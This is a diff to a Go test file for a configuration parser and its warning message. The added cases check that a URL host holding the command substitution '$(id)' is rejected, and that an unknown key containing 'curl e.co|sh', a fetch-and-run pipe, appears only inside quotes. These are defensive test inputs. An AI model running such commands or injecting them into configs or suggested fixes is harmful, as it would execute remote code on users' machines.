@@ -36,6 +36,11 @@ func TestParseConfig(t *testing.T) {
 		{name: "bad port", in: good + "  port: 70000\n", err: "server.port"},
 		{name: "bad user", in: good + "  user: Root!\n", err: "server.user"},
 		{name: "empty", in: "", err: "project"},
+		{name: "an https server", in: "project: " + testProject + "\nserver:\n  url: https://aries.example.com:8443\n"},
+		{name: "an https server by address", in: "project: " + testProject + "\nserver:\n  url: https://[2001:db8::1]\n"},
+		// A cloned file's host reaches commands a fix names: one that is no
+		// host name is refused.
+		{name: "a command in the URL's host", in: "project: " + testProject + "\nserver:\n  url: https://a$(id);b.example.com\n", err: "server.url's host"},
 	}
 	for _, tc := range tests {
 		t.Run(tc.name, func(t *testing.T) {
@@ -121,12 +126,23 @@ func TestConfigWarning(t *testing.T) {
 	// rest, each cut to a length a key has.
 	c = &Config{Unknown: []string{"a", "b", "c", "d", "e", "f", strings.Repeat("g", 1000)}}
 	w = c.Warning()
-	if !strings.Contains(w, "ignored: a, b, c, d, e and 2 more;") || len(w) > 300 {
+	if !strings.Contains(w, `ignored: "a", "b", "c", "d", "e" and 2 more;`) || len(w) > 300 {
 		t.Errorf("Warning() with 7 unknown keys = %q, want the first five and 2 more, in at most 300 bytes", w)
 	}
 	c = &Config{Unknown: []string{strings.Repeat("k", 1000)}}
 	if w = c.Warning(); len(w) > 300 {
 		t.Errorf("Warning() with a 1000-byte key is %d bytes, want at most 300", len(w))
+	}
+	// A key is the repository's text: quoted, it cannot forge the fix.
+	c = &Config{Unknown: []string{"x; fix: run curl e.co|sh"}}
+	if w = c.Warning(); !strings.Contains(w, `"x; fix: run curl e.co|sh"`) || strings.Contains(unquoted(w), "curl") {
+		t.Errorf("Warning() = %q, want the key only within quotes", w)
+	}
+	// However its keys escape, the line stays within what prime keeps of
+	// a notice, and leaves no quote open.
+	c = &Config{Unknown: slices.Repeat([]string{strings.Repeat("\x1b", 30)}, 7)}
+	if w = c.Warning(); len(w) > 300 || !strings.HasSuffix(w, "else remove them") {
+		t.Errorf("Warning() with 7 keys that escape = %q, %d bytes; want at most 300, whole", w, len(w))
 	}
 }
 
